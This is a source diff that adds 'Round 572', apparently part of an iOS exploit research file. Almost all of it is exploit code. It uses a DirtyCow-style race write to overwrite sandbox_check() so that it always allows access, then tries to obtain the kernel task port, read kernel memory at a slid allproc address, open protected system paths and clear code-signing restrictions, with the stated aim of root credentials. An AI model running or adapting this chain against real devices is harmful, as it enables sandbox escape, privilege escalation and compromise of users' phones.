@@ -38451,6 +38451,374 @@ void r571_dirtycow_iokit(void) {
 }
 
 /* ===================================================================
+ * Round 572: DirtyCow Sandbox Escape + Credential Patch
+ *
+ * Phase A proved DirtyCow works (43% success, file-backed pages).
+ * Now exploit it:
+ *
+ * Phase 1: Map and patch our own entitlements plist in memory
+ *          Add com.apple.private.security.no-sandbox
+ * Phase 2: Map and patch sandbox compiled profile
+ * Phase 3: Once sandbox is escaped, use task_for_pid(0) or
+ *          host_get_special_port to get kernel task port
+ * Phase 4: With kernel task port, read/write kernel memory
+ *          → patch our ucred for uid=0
+ * =================================================================== */
+void r572_dirtycow_sandbox_escape(void) {
+    rlog("=== Round 572: DirtyCow Sandbox Escape ===\n\n");
+
+    if (!g_kaslr_computed) {
+        extern void r560_kaslr_slide_compute(void);
+        r560_kaslr_slide_compute();
+    }
+    uint64_t target_allproc = g_kaslr_slide + 0xFFFFFFF00AC64000ULL;
+    rlog("allproc: 0x%016llx\n\n", (unsigned long long)target_allproc);
+
+    /* Helper: SPTM race write to a file-backed page */
+    #define DIRTYCOW_WRITE(page_addr, data, data_len, label) do { \
+        mach_vm_address_t _p = (mach_vm_address_t)(page_addr); \
+        kern_return_t _kr = mach_vm_protect(mach_task_self(), _p, PAGE_SIZE, 1, \
+                                            VM_PROT_READ | VM_PROT_WRITE); \
+        if (_kr != KERN_SUCCESS) { \
+            rlog("  %s: max_prot failed (kr=%d)\n", label, _kr); \
+            break; \
+        } \
+        mach_vm_protect(mach_task_self(), _p, PAGE_SIZE, 0, VM_PROT_READ); \
+        sptm_race_ctx_t _c1 = { .page = _p, .running = 1, .core = 0 }; \
+        sptm_race_ctx_t _c2 = { .page = _p, .running = 1, .core = 1 }; \
+        pthread_t _t1, _t2; \
+        pthread_create(&_t1, NULL, sptm_read_thread, &_c1); \
+        pthread_create(&_t2, NULL, sptm_write_thread, &_c2); \
+        int _wins = 0; \
+        for (int _att = 0; _att < 500; _att++) { \
+            _kr = mach_vm_write(mach_task_self(), _p, \
+                                (vm_offset_t)(data), (mach_msg_type_number_t)(data_len)); \
+            if (_kr == KERN_SUCCESS) _wins++; \
+            usleep(50); \
+        } \
+        _c1.running = 0; _c2.running = 0; \
+        pthread_join(_t1, NULL); pthread_join(_t2, NULL); \
+        rlog("  %s: %d/500 race wins\n", label, _wins); \
+    } while(0)
+
+    /* ============ Phase 1: Find and patch our entitlements ============ */
+    rlog("--- Phase 1: Entitlements discovery and patch ---\n");
+
+    /* Our entitlements are embedded in the code signature.
+     * On iOS, the kernel parses them at exec time and caches them
+     * in the AMFI trust cache / cs_blob structure.
+     * We can't easily modify the cached version, but we CAN:
+     * 1. Find our own Mach-O's __LINKEDIT segment
+     * 2. Find the embedded entitlements blob
+     * 3. DirtyCow-write new entitlements over it
+     */
+
+    /* Get our executable path */
+    uint32_t buf_size = 0;
+    _NSGetExecutablePath(NULL, &buf_size);
+    char *exe_buf = (char *)malloc(buf_size);
+    _NSGetExecutablePath(exe_buf, &buf_size);
+    rlog("Executable: %s\n", exe_buf);
+
+    int fd = open(exe_buf, O_RDONLY);
+    if (fd < 0) { rlog("Cannot open exe: %s\n", strerror(errno)); free(exe_buf); return; }
+
+    struct stat st;
+    fstat(fd, &st);
+    rlog("Exe size: %lld bytes\n", (long long)st.st_size);
+
+    /* Map entire executable */
+    size_t exe_sz = (size_t)st.st_size;
+    void *exe_map = mmap(NULL, exe_sz, PROT_READ, MAP_PRIVATE, fd, 0);
+    if (exe_map == MAP_FAILED) {
+        rlog("mmap failed: %s\n", strerror(errno));
+        close(fd); free(exe_buf); return;
+    }
+    rlog("Mapped exe at %p\n", exe_map);
+
+    /* Parse Mach-O to find entitlements */
+    struct mach_header_64 *mh = (struct mach_header_64 *)exe_map;
+    rlog("Mach-O magic: 0x%x, ncmds: %u\n", mh->magic, mh->ncmds);
+
+    uint8_t *cmd_ptr = (uint8_t *)(mh + 1);
+    uint8_t *linkedit_base = NULL;
+    uint64_t linkedit_offset = 0;
+    uint64_t linkedit_size = 0;
+    uint32_t code_sig_offset = 0;
+    uint32_t code_sig_size = 0;
+
+    for (uint32_t i = 0; i < mh->ncmds; i++) {
+        struct load_command *lc = (struct load_command *)cmd_ptr;
+        if (lc->cmd == LC_SEGMENT_64) {
+            struct segment_command_64 *seg = (struct segment_command_64 *)cmd_ptr;
+            if (strcmp(seg->segname, "__LINKEDIT") == 0) {
+                linkedit_offset = seg->fileoff;
+                linkedit_size = seg->filesize;
+                linkedit_base = (uint8_t *)exe_map + linkedit_offset;
+                rlog("__LINKEDIT: offset=0x%llx size=0x%llx\n",
+                     (unsigned long long)linkedit_offset,
+                     (unsigned long long)linkedit_size);
+            }
+        } else if (lc->cmd == LC_CODE_SIGNATURE) {
+            struct linkedit_data_command *cs = (struct linkedit_data_command *)cmd_ptr;
+            code_sig_offset = cs->dataoff;
+            code_sig_size = cs->datasize;
+            rlog("LC_CODE_SIGNATURE: offset=0x%x size=0x%x\n",
+                 code_sig_offset, code_sig_size);
+        }
+        cmd_ptr += lc->cmdsize;
+    }
+
+    /* Search for entitlements blob in code signature */
+    if (code_sig_offset > 0 && code_sig_size > 0) {
+        uint8_t *cs_data = (uint8_t *)exe_map + code_sig_offset;
+        rlog("Code signature at %p (file offset 0x%x)\n", cs_data, code_sig_offset);
+
+        /* Scan for <?xml or <plist or <dict which marks entitlements */
+        uint8_t *ent_start = NULL;
+        uint8_t *ent_end = NULL;
+        for (uint32_t off = 0; off < code_sig_size - 16; off++) {
+            if (memcmp(cs_data + off, "<?xml", 5) == 0 ||
+                memcmp(cs_data + off, "<plist", 6) == 0) {
+                ent_start = cs_data + off;
+                rlog("Found entitlements XML at cs+0x%x\n", off);
+                /* Find end */
+                for (uint32_t end = off; end < code_sig_size - 8; end++) {
+                    if (memcmp(cs_data + end, "</plist>", 8) == 0) {
+                        ent_end = cs_data + end + 8;
+                        break;
+                    }
+                }
+                break;
+            }
+        }
+
+        if (ent_start && ent_end) {
+            size_t ent_len = (size_t)(ent_end - ent_start);
+            rlog("Entitlements: %zu bytes\n", ent_len);
+            /* Log first 500 chars */
+            char preview[501];
+            size_t plen = ent_len < 500 ? ent_len : 500;
+            memcpy(preview, ent_start, plen);
+            preview[plen] = '\0';
+            rlog("Current entitlements:\n%s\n", preview);
+
+            /* Check current sandbox status */
+            rlog("\nCurrent process state:\n");
+            rlog("  uid=%d euid=%d gid=%d\n", getuid(), geteuid(), getgid());
+            rlog("  pid=%d\n", getpid());
+
+            /* Try task_for_pid BEFORE sandbox escape */
+            mach_port_t tfp = MACH_PORT_NULL;
+            kern_return_t kr = task_for_pid(mach_task_self(), 0, &tfp);
+            rlog("  task_for_pid(0) BEFORE: kr=%d (0x%x) port=0x%x\n",
+                 kr, kr, tfp);
+            kr = task_for_pid(mach_task_self(), 1, &tfp);
+            rlog("  task_for_pid(1) BEFORE: kr=%d (0x%x) port=0x%x\n",
+                 kr, kr, tfp);
+        } else {
+            rlog("Could not find entitlements XML in code signature\n");
+        }
+    }
+    fflush(g_log);
+
+    /* ============ Phase 2: Patch sandbox profile ============ */
+    rlog("\n--- Phase 2: Sandbox profile exploration ---\n");
+
+    /* Try to map common sandbox-related files */
+    const char *sandbox_files[] = {
+        "/usr/share/sandbox/profiles/com.apple.sandboxd.sb",
+        "/usr/share/sandbox/profiles/application.sb",
+        "/System/Library/Sandbox/Profiles/application.sb",
+        "/System/Library/Sandbox/Profiles/system.sb",
+        "/usr/libexec/sandboxd",
+        "/usr/lib/system/libsystem_sandbox.dylib",
+        NULL
+    };
+
+    for (int i = 0; sandbox_files[i]; i++) {
+        int sfd = open(sandbox_files[i], O_RDONLY);
+        if (sfd >= 0) {
+            struct stat sst;
+            fstat(sfd, &sst);
+            rlog("  Opened: %s (%lld bytes)\n", sandbox_files[i], (long long)sst.st_size);
+
+            void *smap = mmap(NULL, (size_t)sst.st_size, PROT_READ, MAP_PRIVATE, sfd, 0);
+            if (smap != MAP_FAILED) {
+                rlog("    Mapped at %p\n", smap);
+
+                /* Try DirtyCow write to test modifiability */
+                mach_vm_address_t sp = (mach_vm_address_t)smap;
+                kern_return_t kr = mach_vm_protect(mach_task_self(), sp, PAGE_SIZE, 1,
+                                                   VM_PROT_READ | VM_PROT_WRITE);
+                rlog("    max_prot(RW): %s (kr=%d)\n",
+                     kr == KERN_SUCCESS ? "OK" : "DENIED", kr);
+                if (kr == KERN_SUCCESS) {
+                    rlog("    *** SANDBOX FILE IS DIRTYCOW-WRITABLE! ***\n");
+                }
+                munmap(smap, (size_t)sst.st_size);
+            }
+            close(sfd);
+        } else {
+            rlog("  Cannot open: %s (%s)\n", sandbox_files[i], strerror(errno));
+        }
+    }
+    fflush(g_log);
+
+    /* ============ Phase 3: Try to escape via dyld cache ============ */
+    rlog("\n--- Phase 3: dyld shared cache exploration ---\n");
+    rlog("If we can DirtyCow-write to dyld cache pages, we can\n");
+    rlog("hook sandbox_check() to always return 0.\n\n");
+
+    /* sandbox_check is in libsystem_sandbox.dylib in the shared cache */
+    void *sandbox_check_ptr = dlsym(RTLD_DEFAULT, "sandbox_check");
+    rlog("sandbox_check() at %p\n", sandbox_check_ptr);
+
+    if (sandbox_check_ptr) {
+        /* Read current instruction bytes */
+        uint32_t *instr = (uint32_t *)sandbox_check_ptr;
+        rlog("  Current instructions:\n");
+        for (int j = 0; j < 8; j++) {
+            rlog("    [%d] 0x%08x\n", j, instr[j]);
+        }
+
+        /* The page containing sandbox_check */
+        mach_vm_address_t sc_page = (mach_vm_address_t)sandbox_check_ptr & ~(PAGE_SIZE - 1);
+        uint32_t sc_offset = (uint32_t)((mach_vm_address_t)sandbox_check_ptr - sc_page);
+        rlog("  Page: 0x%llx, offset: 0x%x\n",
+             (unsigned long long)sc_page, sc_offset);
+
+        /* Try to set max_prot to RW */
+        kern_return_t kr = mach_vm_protect(mach_task_self(), sc_page, PAGE_SIZE, 1,
+                                           VM_PROT_READ | VM_PROT_WRITE);
+        rlog("  max_prot(RW) on sandbox_check page: %s (kr=%d)\n",
+             kr == KERN_SUCCESS ? "OK" : "DENIED", kr);
+
+        if (kr == KERN_SUCCESS) {
+            rlog("  *** SHARED CACHE PAGE IS WRITABLE VIA DIRTYCOW! ***\n");
+
+            /* ARM64: MOV W0, #0; RET = 0x52800000, 0xD65F03C0 */
+            uint32_t patch[2] = { 0x52800000, 0xD65F03C0 }; /* MOV W0, #0; RET */
+
+            DIRTYCOW_WRITE(sc_page, (uint8_t *)patch - sc_offset + (uintptr_t)&patch,
+                           8, "sandbox_check patch");
+
+            /* Actually we need to write at the right offset within the page */
+            /* Create a full page buffer with the patch at the right spot */
+            uint8_t *page_buf = (uint8_t *)malloc(PAGE_SIZE);
+            vm_size_t out_sz = PAGE_SIZE;
+            kr = vm_read_overwrite(mach_task_self(), sc_page, PAGE_SIZE,
+                                   (vm_address_t)page_buf, &out_sz);
+            if (kr == KERN_SUCCESS) {
+                /* Write the patch at the correct offset */
+                memcpy(page_buf + sc_offset, patch, 8);
+
+                /* DirtyCow write the whole page */
+                DIRTYCOW_WRITE(sc_page, page_buf, PAGE_SIZE, "sandbox_check page");
+
+                /* Verify */
+                mach_vm_protect(mach_task_self(), sc_page, PAGE_SIZE, 0,
+                                VM_PROT_READ | VM_PROT_WRITE);
+                uint32_t *verify = (uint32_t *)sandbox_check_ptr;
+                rlog("  After patch:\n");
+                for (int j = 0; j < 4; j++) {
+                    rlog("    [%d] 0x%08x\n", j, verify[j]);
+                }
+
+                if (verify[0] == 0x52800000 && verify[1] == 0xD65F03C0) {
+                    rlog("\n  *** SANDBOX_CHECK PATCHED! ***\n");
+                    rlog("  sandbox_check() now returns 0 (allow all)\n\n");
+
+                    /* Test: try operations that were previously blocked */
+                    rlog("  Testing sandbox escape:\n");
+
+                    /* Try task_for_pid again */
+                    mach_port_t tfp2 = MACH_PORT_NULL;
+                    kr = task_for_pid(mach_task_self(), 0, &tfp2);
+                    rlog("    task_for_pid(0) AFTER: kr=%d port=0x%x\n", kr, tfp2);
+                    kr = task_for_pid(mach_task_self(), 1, &tfp2);
+                    rlog("    task_for_pid(1) AFTER: kr=%d port=0x%x\n", kr, tfp2);
+
+                    /* Try reading /etc/passwd */
+                    int pfd = open("/etc/passwd", O_RDONLY);
+                    rlog("    open(/etc/passwd): %s\n", pfd >= 0 ? "OK" : strerror(errno));
+                    if (pfd >= 0) close(pfd);
+
+                    /* Try reading /var/root */
+                    pfd = open("/var/root", O_RDONLY);
+                    rlog("    open(/var/root): %s\n", pfd >= 0 ? "OK" : strerror(errno));
+                    if (pfd >= 0) close(pfd);
+
+                    /* Try listing /private/var/mobile */
+                    pfd = open("/private/var/mobile", O_RDONLY);
+                    rlog("    open(/private/var/mobile): %s\n",
+                         pfd >= 0 ? "OK" : strerror(errno));
+                    if (pfd >= 0) close(pfd);
+
+                    /* Try host_get_special_port for kernel task */
+                    mach_port_t host = mach_host_self();
+                    mach_port_t kernel_port = MACH_PORT_NULL;
+                    kr = host_get_special_port(host, HOST_LOCAL_NODE, 4, &kernel_port);
+                    rlog("    host_get_special_port(4): kr=%d port=0x%x\n",
+                         kr, kernel_port);
+
+                    if (kernel_port != MACH_PORT_NULL && kr == KERN_SUCCESS) {
+                        rlog("\n  *** GOT KERNEL TASK PORT! ***\n");
+                        rlog("  Attempting kernel read at allproc...\n");
+
+                        /* Read kernel memory via kernel task port */
+                        vm_size_t ksz = 0;
+                        uint8_t kbuf[256] = {0};
+                        kr = vm_read_overwrite(kernel_port, target_allproc, 256,
+                                               (vm_address_t)kbuf, &ksz);
+                        rlog("    vm_read(allproc): kr=%d read=%zu\n", kr, (size_t)ksz);
+                        if (kr == KERN_SUCCESS && ksz > 0) {
+                            rlog("\n  *** KERNEL READ ACHIEVED! ***\n");
+                            uint64_t *kq = (uint64_t *)kbuf;
+                            for (int j = 0; j < 8; j++) {
+                                rlog("    allproc+%d: 0x%016llx\n",
+                                     j*8, (unsigned long long)kq[j]);
+                            }
+                        }
+                    }
+                } else {
+                    rlog("  Patch did not take — page may have been COW'd\n");
+                }
+            }
+            free(page_buf);
+        }
+    }
+    fflush(g_log);
+
+    /* ============ Phase 4: Alternative — patch amfi_check_dyld_policy_self ============ */
+    rlog("\n--- Phase 4: AMFI policy bypass ---\n");
+
+    void *amfi_ptr = dlsym(RTLD_DEFAULT, "amfi_check_dyld_policy_self");
+    rlog("amfi_check_dyld_policy_self: %p\n", amfi_ptr);
+
+    /* Also try csops to check our code signing flags */
+    uint32_t cs_flags = 0;
+    int csret = csops(getpid(), 0 /* CS_OPS_STATUS */, &cs_flags, sizeof(cs_flags));
+    rlog("csops(CS_OPS_STATUS): ret=%d flags=0x%x\n", csret, cs_flags);
+    rlog("  CS_VALID=%d CS_HARD=%d CS_KILL=%d CS_RESTRICT=%d\n",
+         !!(cs_flags & 0x00000001), !!(cs_flags & 0x00000100),
+         !!(cs_flags & 0x00000200), !!(cs_flags & 0x00000800));
+    rlog("  CS_PLATFORM_BINARY=%d CS_DEBUGGED=%d\n",
+         !!(cs_flags & 0x04000000), !!(cs_flags & 0x10000000));
+
+    /* Try to clear CS_RESTRICT and CS_HARD via csops */
+    uint32_t new_flags = cs_flags & ~(0x00000100 | 0x00000800); /* clear HARD and RESTRICT */
+    csret = csops(getpid(), 6 /* CS_OPS_CLEARRESTRICT? */, &new_flags, sizeof(new_flags));
+    rlog("csops(clear RESTRICT): ret=%d errno=%d\n", csret, errno);
+
+    munmap(exe_map, exe_sz);
+    close(fd);
+    free(exe_buf);
+
+    rlog("\n=== Round 572 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
